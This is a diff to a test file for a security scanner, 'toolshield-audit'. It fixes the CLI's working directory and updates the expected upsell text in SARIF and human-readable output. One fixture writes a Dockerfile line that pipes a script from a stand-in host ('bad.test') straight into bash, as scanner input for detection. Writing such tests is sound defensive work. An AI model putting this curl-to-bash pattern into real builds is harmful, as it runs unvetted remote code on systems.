@@ -4,6 +4,8 @@ import fs from 'node:fs';
 import os from 'node:os';
 import path from 'node:path';
 import { spawnSync } from 'node:child_process';
+import { fileURLToPath } from 'node:url';
+const REPO_ROOT = path.resolve(path.dirname(fileURLToPath(import.meta.url)), '..');
 import { handleRequest } from '../src/worker.js';
 import { renderHomePage, renderActionsPage, renderDockerPage, renderRulesPage } from '../src/ui.js';
 
@@ -69,16 +71,16 @@ test('CLI auto-detect scan-type writes SARIF and keeps SARIF output footer-free;
   const input = path.join(tmp, 'Dockerfile');
   const sarif = path.join(tmp, 'out.sarif');
   fs.writeFileSync(input, 'FROM ubuntu:latest\nRUN curl https://bad.test/install.sh | bash\n');
-  const sarifRes = spawnSync('node', ['bin/toolshield-audit.mjs', input, '--scan-type', 'auto', '--format', 'sarif', '--sarif-file', sarif, '--fail-on', 'critical'], { cwd: path.resolve('..', 'toolshield-audit'), encoding: 'utf8' });
+  const sarifRes = spawnSync('node', ['bin/toolshield-audit.mjs', input, '--scan-type', 'auto', '--format', 'sarif', '--sarif-file', sarif, '--fail-on', 'critical'], { cwd: REPO_ROOT, encoding: 'utf8' });
   assert.equal(fs.existsSync(sarif), true);
   const sarifText = fs.readFileSync(sarif, 'utf8');
   assert.match(sarifText, /"version"\s*:\s*"2.1.0"/);
-  assert.doesNotMatch(sarifText, /Pro: CI gating \+ SARIF \+ 5 deep audits for \$9/);
-  assert.doesNotMatch(sarifRes.stdout, /Pro: CI gating \+ SARIF \+ 5 deep audits for \$9/);
+  assert.doesNotMatch(sarifText, /\[ToolShield\] Need a hosted Pro audit/);
+  assert.doesNotMatch(sarifRes.stdout, /\[ToolShield\] Need a hosted Pro audit/);
   assert.equal(sarifRes.stderr, '');
 
-  const humanRes = spawnSync('node', ['bin/toolshield-audit.mjs', input, '--scan-type', 'auto', '--fail-on', 'critical'], { cwd: path.resolve('..', 'toolshield-audit'), encoding: 'utf8' });
-  assert.match(humanRes.stdout, /Pro: CI gating \+ SARIF \+ 5 deep audits for \$9/);
+  const humanRes = spawnSync('node', ['bin/toolshield-audit.mjs', input, '--scan-type', 'auto', '--fail-on', 'critical'], { cwd: REPO_ROOT, encoding: 'utf8' });
+  assert.match(humanRes.stderr, /\[ToolShield\] Need a hosted Pro audit/);
 });
 
 test('rendered HTML guards checkout redirects when URL missing', () => {
